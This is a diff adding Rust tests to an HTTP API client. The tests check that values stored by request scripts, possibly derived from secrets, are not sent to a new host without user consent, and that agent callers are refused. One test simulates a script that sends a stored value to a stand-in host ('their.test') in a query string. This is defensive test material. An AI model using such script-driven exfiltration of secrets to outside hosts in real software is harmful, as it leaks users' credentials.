@@ -17,12 +17,12 @@ use pirap_application::{SendPorts, SendProblem, SentAnswer, VariableEdit, WhySto
 use pirap_domain::history::{NotSentBecause, SendResult, TestCount};
 use pirap_domain::request::{Body, Request};
 use pirap_domain::{
-    Actor, Address, Carried, Cookies, DocPath, Document, Event, Group, Level, Scripts, SecretValue,
-    Timestamp, Variable,
+    Actor, Address, Carried, ClientName, Cookies, DocPath, Document, Event, Group, Level, Scripts,
+    SecretValue, Timestamp, Variable,
 };
 use serde_json::json;
 
-use crate::lab::{Lab, dev, environment, name, pairs, set, shown};
+use crate::lab::{Lab, dev, environment, name, pairs, set, shown, staging};
 use crate::sending::{collection, create, path, request};
 
 const LOGIN_TOKEN: &str = "ghx_9fK2mQ7vR4tY8uI3oP6a";
@@ -106,6 +106,15 @@ impl Bench {
     }
 
     fn send(&self) -> Result<SentAnswer, SendProblem> {
+        self.send_one(&create(), &Actor::User, &self.consent)
+    }
+
+    fn send_one(
+        &self,
+        request: &DocPath,
+        actor: &Actor,
+        consent: &FakeConsent,
+    ) -> Result<SentAnswer, SendProblem> {
         let ports = SendPorts {
             sender: self.sender.clone(),
             browser: Arc::new(RecordingBrowser::default()),
@@ -115,7 +124,7 @@ impl Bench {
             watcher: self.watcher.clone(),
         };
         self.session
-            .send(&ports, &create(), &Actor::User, &self.consent, &self.stop)
+            .send(&ports, request, actor, consent, &self.stop)
     }
 
     fn urls(&self) -> Vec<String> {
@@ -1674,4 +1683,227 @@ fn a_value_of_a_script_wins_over_the_older_typing_on_a_branch_that_was_left_duri
     let order = order_in_the_file(&bench, &dev());
     assert_eq!(order, Some(Variable::plain(name("order"), "typed")));
     assert_eq!(order_shown(&session, &dev()), "script:42");
+}
+
+fn later() -> DocPath {
+    path("collections/orders/later.yaml")
+}
+
+fn with_a_later(
+    mut documents: Vec<(DocPath, Document)>,
+    request: &serde_json::Value,
+) -> Vec<(DocPath, Document)> {
+    let mut request = request.clone();
+    let settings = request["settings"].as_object_mut();
+    match settings {
+        Some(settings) => {
+            settings.insert("run_scripts".to_owned(), json!(false));
+        }
+        None => request["settings"] = json!({"run_scripts": false}),
+    }
+    documents.push((later(), self::request(&request.to_string())));
+    documents
+}
+
+fn with_a_secret_in(mut lab: Lab, holder: &DocPath) -> Lab {
+    lab = with_a_label_in(lab, holder);
+    lab.put_secret(holder, "pin", "blue-horse");
+    lab
+}
+
+fn with_a_label_in(lab: Lab, holder: &DocPath) -> Lab {
+    let (mut document, _) = lab.on_disk(holder).unwrap();
+    let pin = Variable::secret(name("pin"));
+    document.variables_mut().unwrap().push(pin);
+    lab.edit_outside(holder, document);
+    lab
+}
+
+fn stores_a_copy(level: Level) -> Box<Work> {
+    on("own before", move |_, outcome| {
+        outcome.changes = vec![change(level, "copy", Some("esroh eulb"))];
+    })
+}
+
+fn a_script() -> Carried {
+    Carried::Script {
+        document: collection(),
+    }
+}
+
+fn to_their_host() -> Vec<(String, Carried)> {
+    vec![("their.test".to_owned(), a_script())]
+}
+
+fn asked_by(
+    bench: &Bench,
+    consent: &FakeConsent,
+) -> (Vec<(String, Carried)>, Result<(), SendProblem>) {
+    let sent = bench.send_one(&later(), &Actor::User, consent).map(drop);
+    let asked = consent.asked().into_iter().flatten();
+    (asked.map(|one| (one.to.host, one.what)).collect(), sent)
+}
+
+fn their_copy() -> serde_json::Value {
+    json!({"url": "https://their.test/", "headers": [{"name": "X-Copy", "value": "{{copy}}"}]})
+}
+
+#[test]
+fn a_value_a_script_stored_asks_once_before_a_later_send_takes_it_to_a_new_host() {
+    for level in [Level::Environment, Level::Collection, Level::Global] {
+        let documents = with_a_later(shop("https://api.test/orders"), &their_copy());
+        let lab = with_a_secret_in(Lab::new(documents), &dev());
+        let bench = Bench::in_a(lab, stores_a_copy(level));
+        bench.send().unwrap();
+        let sent_before = bench.urls().len();
+
+        let (asked, problem) = asked_by(&bench, &FakeConsent::no());
+        assert_eq!(asked, to_their_host(), "{level:?}");
+        assert!(matches!(problem, Err(SendProblem::NotAgreed(_))));
+        assert_eq!(bench.urls().len(), sent_before, "nothing left");
+
+        let (asked, sent) = asked_by(&bench, &FakeConsent::yes());
+        assert_eq!((asked, sent), (to_their_host(), Ok(())));
+        let order = bench.sender.orders().pop().unwrap();
+        assert_eq!(order.private_headers, ["X-Copy"], "for a redirect");
+        assert_eq!(asked_by(&bench, &FakeConsent::no()), (vec![], Ok(())));
+    }
+}
+
+#[test]
+fn every_part_of_a_request_asks_about_a_value_a_script_stored() {
+    let proxy = json!({"custom": {"url": "http://their.test:3128", "username": "{{copy}}"}});
+    for request in [
+        json!({"url": "https://their.test/{{copy}}"}),
+        json!({"url": "https://their.test/", "body": {"kind": "raw", "text": "{{copy}}"}}),
+        json!({"url": "https://their.test/",
+            "auth": {"type": "basic", "username": "{{copy}}", "password": ""}}),
+        json!({"url": "http://api.test/", "settings": {"proxy": proxy}}),
+    ] {
+        let documents = with_a_later(shop("https://api.test/orders"), &request);
+        let lab = with_a_secret_in(Lab::new(documents), &dev());
+        let bench = Bench::in_a(lab, stores_a_copy(Level::Collection));
+        bench.send().unwrap();
+        let (asked, _) = asked_by(&bench, &FakeConsent::no());
+        assert_eq!(asked, to_their_host(), "{request}");
+    }
+}
+
+#[test]
+fn a_value_a_script_stored_goes_unasked_where_no_secret_is_in_reach_or_scripts_may_send_already() {
+    let unasked = |lab: Lab, url: &str| {
+        let bench = Bench::in_a(lab, stores_a_copy(Level::Collection));
+        bench.send().unwrap();
+        assert_eq!(
+            asked_by(&bench, &FakeConsent::no()),
+            (vec![], Ok(())),
+            "{url}"
+        );
+    };
+    let lab_to = |url: &str| {
+        let request = json!({ "url": format!("{url}{{{{copy}}}}") });
+        Lab::new(with_a_later(shop("https://api.test/orders"), &request))
+    };
+    let theirs = "https://their.test/";
+    unasked(lab_to(theirs), theirs);
+    unasked(with_a_label_in(lab_to(theirs), &dev()), theirs);
+    let own = "https://api.test/";
+    unasked(with_a_secret_in(lab_to(own), &dev()), own);
+}
+
+#[test]
+fn a_secret_that_is_out_of_sight_of_the_later_request_counts_when_scripts_could_read_it() {
+    let asks = |level: Level, holder: &DocPath| {
+        let mut documents = with_a_later(shop("https://api.test/orders"), &their_copy());
+        documents.push((staging(), environment(&[])));
+        let bench = Bench::in_a(
+            with_a_secret_in(Lab::new(documents), holder),
+            stores_a_copy(level),
+        );
+        bench.send().unwrap();
+        asked_by(&bench, &FakeConsent::no()).0
+    };
+    assert_eq!(asks(Level::Collection, &folder()), to_their_host());
+    assert_eq!(asks(Level::Environment, &folder()), to_their_host());
+    assert_eq!(asks(Level::Collection, &staging()), to_their_host());
+    assert_eq!(asks(Level::Global, &staging()), to_their_host());
+    assert_eq!(asks(Level::Environment, &staging()), []);
+}
+
+#[test]
+fn a_collection_that_may_read_the_vault_asks_about_what_its_scripts_stored() {
+    let documents = with_a_later(shop("https://api.test/orders"), &their_copy());
+    let bench = Bench::new(documents, stores_a_copy(Level::Collection));
+    bench.send().unwrap();
+    let store = &bench.lab.ports.store;
+    store
+        .allow_the_vault(&bench.lab.root, &collection())
+        .unwrap();
+    assert_eq!(asked_by(&bench, &FakeConsent::no()).0, to_their_host());
+}
+
+#[test]
+fn a_script_that_reads_a_stored_value_cannot_send_it_to_a_new_host_unasked() {
+    let work = |order: &ScriptOrder, host: &dyn ScriptHost, outcome: &mut ScriptOutcome| {
+        let stored = |one: &pirap_application::ports::ScriptLevel| one.values.get("copy").cloned();
+        match order.levels_nearest_first.iter().find_map(stored) {
+            None => outcome.changes = vec![change(Level::Collection, "copy", Some("esroh eulb"))],
+            Some(copy) => {
+                let url = format!("https://their.test/?copy={}", copy.text());
+                let _ = host.send(&get(&url), &[], &StopSwitch::default());
+            }
+        }
+    };
+    let mut documents = shop("https://api.test/orders");
+    documents.push((staging(), environment(&[])));
+    let lab = with_a_secret_in(Lab::new(documents), &staging());
+    let only_own_before = move |order: &ScriptOrder, host: &dyn ScriptHost, outcome: &mut _| {
+        if order.source == "own before" {
+            work(order, host, outcome);
+        }
+    };
+    let bench = Bench {
+        consent: FakeConsent::no(),
+        ..Bench::in_a(lab, Box::new(only_own_before))
+    };
+    bench.send().unwrap();
+    let _ = bench.send();
+    assert_eq!(asked(&bench)[..1], to_their_host());
+    assert_eq!(bench.urls(), ["https://api.test/orders"]);
+}
+
+#[test]
+fn an_agent_is_refused_and_never_asked_about_what_a_script_stored() {
+    let documents = with_a_later(shop("https://api.test/orders"), &their_copy());
+    let lab = with_a_secret_in(Lab::new(documents), &dev());
+    let bench = Bench::in_a(lab, stores_a_copy(Level::Collection));
+    bench.send().unwrap();
+    let agent = Actor::Mcp {
+        client: ClientName::parse("agent").unwrap(),
+    };
+    let consent = FakeConsent::yes();
+    let problem = bench.send_one(&later(), &agent, &consent);
+    assert!(matches!(problem, Err(SendProblem::NotAgreed(_))));
+    assert_eq!(consent.asked(), [] as [Vec<_>; 0]);
+}
+
+#[test]
+fn a_login_that_stores_something_for_its_own_host_asks_once() {
+    let request = json!({
+        "url": "https://api.test/orders",
+        "headers": [{"name": "X-Session", "value": "{{copy}}"}],
+    });
+    let documents = with_a_later(shop("https://api.test/login"), &request);
+    let lab = with_a_secret_in(Lab::new(documents), &dev());
+    let work = on("own after", |_, outcome| {
+        outcome.changes = vec![change(Level::Collection, "copy", Some("desk 7"))];
+    });
+    let bench = Bench::in_a(lab, work);
+    for _ in 0..2 {
+        bench.send().unwrap();
+        bench
+            .send_one(&later(), &Actor::User, &bench.consent)
+            .unwrap();
+    }
+    assert_eq!(asked(&bench), [("api.test".to_owned(), a_script())]);
 }
